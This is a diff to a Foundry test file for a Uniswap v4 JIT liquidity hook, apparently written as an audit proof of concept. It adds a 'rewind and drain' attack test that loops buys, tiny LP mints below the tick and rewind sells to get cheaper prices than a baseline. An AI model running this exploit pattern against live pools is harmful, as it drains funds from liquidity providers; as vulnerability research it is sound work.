@@ -24,6 +24,9 @@ import {UniversalJitHook} from "src/v4-hook/UniversalJitHook.sol";
 import {MockERC20} from "solmate/src/test/utils/mocks/MockERC20.sol";
 import {IJITOracle} from "src/Oracle/IJITOracle.sol";
 import {MockMerchantController} from "../Helpers/utils/mocks/MockMerchantController.sol";
+interface IPermit2 {
+    function approve(address token, address spender, uint160 amount, uint48 expiration) external;
+}
 
 contract UniversalJitHookTest is Test, Deployers {
     using EasyPosm for IPositionManager;
@@ -78,6 +81,17 @@ contract UniversalJitHookTest is Test, Deployers {
         uasset.approve(address(poolManager), type(uint256).max);
         usdc.approve(address(swapRouter), type(uint256).max);
         uasset.approve(address(swapRouter), type(uint256).max);
+        // Approvals for LP minting via positionManager (used in PoC test)
+        usdc.approve(address(positionManager), type(uint256).max);
+        uasset.approve(address(positionManager), type(uint256).max);
+        // Approvals for Permit2 (periphery pulls via Permit2)
+        address PERMIT2 = 0x000000000022D473030F116dDEE9F6B43aC78BA3;
+        usdc.approve(PERMIT2, type(uint256).max);
+        uasset.approve(PERMIT2, type(uint256).max);
+        // Also set Permit2 allowance to the spender (positionManager)
+        IPermit2 permit2 = IPermit2(PERMIT2);
+        permit2.approve(address(usdc), address(positionManager), type(uint160).max, uint48(block.timestamp + 10_000_000));
+        permit2.approve(address(uasset), address(positionManager), type(uint160).max, uint48(block.timestamp + 10_000_000));
         vm.stopPrank();
 
         // Deploy the hook to an address with the correct flags
@@ -1143,5 +1157,167 @@ contract UniversalJitHookTest is Test, Deployers {
             "Pool state should change after swap"
         );
     }
+
+    /// @notice Align a tick to the pool's tick spacing (rounding down)
+    function _alignToSpacing(int24 tick) internal view returns (int24) {
+        int24 spacing = poolKey.tickSpacing;
+        int24 rem = tick % spacing;
+        // Solidity % keeps sign of lhs; adjust to floor division behavior
+        if (rem < 0) {
+            return tick - rem - spacing;
+        }
+        return tick - rem;
+    }
+
+    /// @notice Step 1: small buy 0->1 (USDC -> uAsset) and log
+    function _attackBuy(uint256 buyAmountIn) internal {
+        uint256 usdcBefore = usdc.balanceOf(user);
+        uint256 uassetBefore = uasset.balanceOf(user);
+        _performSwap(true, buyAmountIn, user);
+        (uint160 spAfter, int24 tickAfter) = _getPoolState();
+        uint256 usdcAfter = usdc.balanceOf(user);
+        uint256 uassetAfter = uasset.balanceOf(user);
+        console.log("BUY - tick:", int256(tickAfter));
+        console.log("BUY - sqrtPriceX96:", uint256(spAfter));
+        console.log("BUY - user USDC spent:", usdcBefore - usdcAfter);
+        console.log("BUY - user uAsset received:", uassetAfter - uassetBefore);
+    }
+
+    /// @notice Step 2: add a tiny LP below current tick (token0-only) and log
+    function _attackAddTinyLP() internal {
+        (, int24 tickAfterBuy) = _getPoolState();
+        int24 upper = _alignToSpacing(tickAfterBuy);
+        int24 lower = upper - poolKey.tickSpacing * 2;
+        if (lower < TickMath.MIN_TICK + poolKey.tickSpacing) {
+            lower = TickMath.MIN_TICK + poolKey.tickSpacing;
+        }
+        uint256 tinyLiquidity = 1e6;
+        uint256 amount0Max = type(uint256).max;
+        uint256 amount1Max = type(uint256).max;
+        vm.startPrank(user);
+        (uint256 lpTokenId, BalanceDelta lpDelta) = positionManager.mint(
+            poolKey, lower, upper, tinyLiquidity, amount0Max, amount1Max, user, block.timestamp + 1, Constants.ZERO_BYTES
+        );
+        vm.stopPrank();
+        console.log("LP MINT - tokenId:", lpTokenId);
+        console.log("LP MINT - tickLower:", int256(lower));
+        console.log("LP MINT - tickUpper:", int256(upper));
+        console.log("LP MINT - amount0 in (USDC):", int256(lpDelta.amount0()));
+        console.log("LP MINT - amount1 in (uAsset):", int256(lpDelta.amount1()));
+    }
+
+    /// @notice Step 3: tiny sell 1->0 (uAsset -> USDC) to rewind and log
+    function _attackRewindSell(uint256 rewindAmountIn) internal {
+        uint256 usdcBefore = usdc.balanceOf(user);
+        uint256 uassetBefore = uasset.balanceOf(user);
+        _performSwap(false, rewindAmountIn, user);
+        (uint160 spAfter, int24 tickAfter) = _getPoolState();
+        uint256 usdcAfter = usdc.balanceOf(user);
+        uint256 uassetAfter = uasset.balanceOf(user);
+        console.log("REWIND SELL - tick:", int256(tickAfter));
+        console.log("REWIND SELL - sqrtPriceX96:", uint256(spAfter));
+        console.log("REWIND SELL - user USDC received:", usdcAfter - usdcBefore);
+        console.log("REWIND SELL - user uAsset spent:", uassetBefore - uassetAfter);
+        console.log("HOOK CLAIMS - USDC:", _usdcClaims());
+        console.log("HOOK CLAIMS - uAsset:", _uassetClaims());
+        console.log("CONTROLLER MINT/BURN - minted uAsset:", _mintedUasset());
+        console.log("CONTROLLER MINT/BURN - burned uAsset:", _burnedUasset());
+    }
+
+    /// @notice Baseline: perform N consecutive buys without LP or rewind; returns totals
+    function _runBaselineBuys(uint256 iterations, uint256 amountIn)
+        internal
+        returns (uint256 usdcSpent, uint256 uassetGained)
+    {
+        uint256 usdcBefore = usdc.balanceOf(user);
+        uint256 uassetBefore = uasset.balanceOf(user);
+        for (uint256 j = 0; j < iterations; j++) {
+            _performSwap(true, amountIn, user);
+        }
+        uint256 usdcAfter = usdc.balanceOf(user);
+        uint256 uassetAfter = uasset.balanceOf(user);
+        usdcSpent = usdcBefore - usdcAfter;
+        uassetGained = uassetAfter - uassetBefore;
+    }
+
+    /// @notice Attack loop: repeated buy + tiny LP + rewind; returns net totals
+    function _runAttackLoop(uint256 iterations, uint256 buyAmountIn, uint256 rewindAmountIn)
+        internal
+        returns (uint256 usdcSpent, uint256 uassetGained)
+    {
+        uint256 usdcBefore = usdc.balanceOf(user);
+        uint256 uassetBefore = uasset.balanceOf(user);
+        for (uint256 i = 0; i < iterations; i++) {
+            console.log("---- Iteration BEGIN ----");
+            console.log("Iteration number:", i);
+            _attackBuy(buyAmountIn);
+            _attackAddTinyLP();
+            _attackRewindSell(rewindAmountIn);
+            console.log("---- Iteration END ----");
+            console.log("Iteration number:", i);
+        }
+        uint256 usdcAfter = usdc.balanceOf(user);
+        uint256 uassetAfter = uasset.balanceOf(user);
+        usdcSpent = usdcBefore - usdcAfter;
+        uassetGained = uassetAfter - uassetBefore;
+    }
+
+    /// @notice PoC for "rewind and drain" attack using tiny LP below tick to reset price and repeatedly buy from JIT cheaper
+    function test_PoC_RewindDrainAttack() public {
+        // Setup oracle JIT: band centered at 0 with spread 60, range 120 and ample liquidity
+        // Ensure enough time has passed for first oracle update (MIN_FREQUENCY = 5s)
+        vm.warp(block.timestamp + 6 seconds);
+        _setOraclePrice(0, 60, 120, 5_000_000);
+
+        // Track attacker balances and pool state
+        uint256 attackerPreUSDC = usdc.balanceOf(user);
+        uint256 attackerPreUAsset = uasset.balanceOf(user);
+        (uint160 spBefore, int24 tickBefore) = _getPoolState();
+        console.log("ATTACK START - tick:", int256(tickBefore));
+        console.log("ATTACK START - sqrtPriceX96:", uint256(spBefore));
+        console.log("ATTACK START - user USDC:", attackerPreUSDC);
+        console.log("ATTACK START - user uAsset:", attackerPreUAsset);
+
+        // Parameters
+        uint256 buyAmountIn = 1e16; // small buy amount to move tick slightly upward and consume JIT marginally
+        uint256 rewindAmountIn = 1e15; // tiny sell to push tick back down over the tiny LP we add
+        uint256 iterations = 3;
+
+        // Snapshot state to compare attack vs baseline fairly
+        uint256 snap = vm.snapshot();
+
+        // Attack scenario
+        (uint256 attackerUSDCSpent, uint256 attackerUAssetGained) = _runAttackLoop(iterations, buyAmountIn, rewindAmountIn);
+        console.log("ATTACK END - hook USDC claims:", _usdcClaims());
+        console.log("ATTACK END - hook uAsset claims:", _uassetClaims());
+
+        // Effective price for attack path (USDC per uAsset, 18 decimals)
+        if (attackerUAssetGained > 0) {
+            uint256 attackAvgPriceWad = (attackerUSDCSpent * 1e18) / attackerUAssetGained;
+            console.log("ATTACK AVG PRICE (USDC per uAsset, 1e18):", attackAvgPriceWad);
+        } else {
+            console.log("ATTACK AVG PRICE: no uAsset gained, skipping calc");
+        }
+
+        // -------------------------------
+        // Baseline path: same number of buys, without tiny LP or rewind
+        // -------------------------------
+        bool ok = vm.revertTo(snap);
+        require(ok, "snapshot revert failed");
+
+        (uint256 baselineUSDCSpent, uint256 baselineUAssetGained) = _runBaselineBuys(iterations, buyAmountIn);
+        console.log("BASELINE - total USDC spent:", baselineUSDCSpent);
+        console.log("BASELINE - total uAsset gained:", baselineUAssetGained);
+        if (baselineUAssetGained > 0) {
+            uint256 baselineAvgPriceWad = (baselineUSDCSpent * 1e18) / baselineUAssetGained;
+            console.log("BASELINE AVG PRICE (USDC per uAsset, 1e18):", baselineAvgPriceWad);
+        } else {
+            console.log("BASELINE AVG PRICE: no uAsset gained, skipping calc");
+        }
+
+        console.log("AVERAGE PRICE USING ATTACK PATH:", (attackerUSDCSpent * 1e18) / attackerUAssetGained);
+        console.log("AVERAGE PRICE USING BASELINE PATH:", (baselineUSDCSpent * 1e18) / baselineUAssetGained);
+    }
+
 
 }
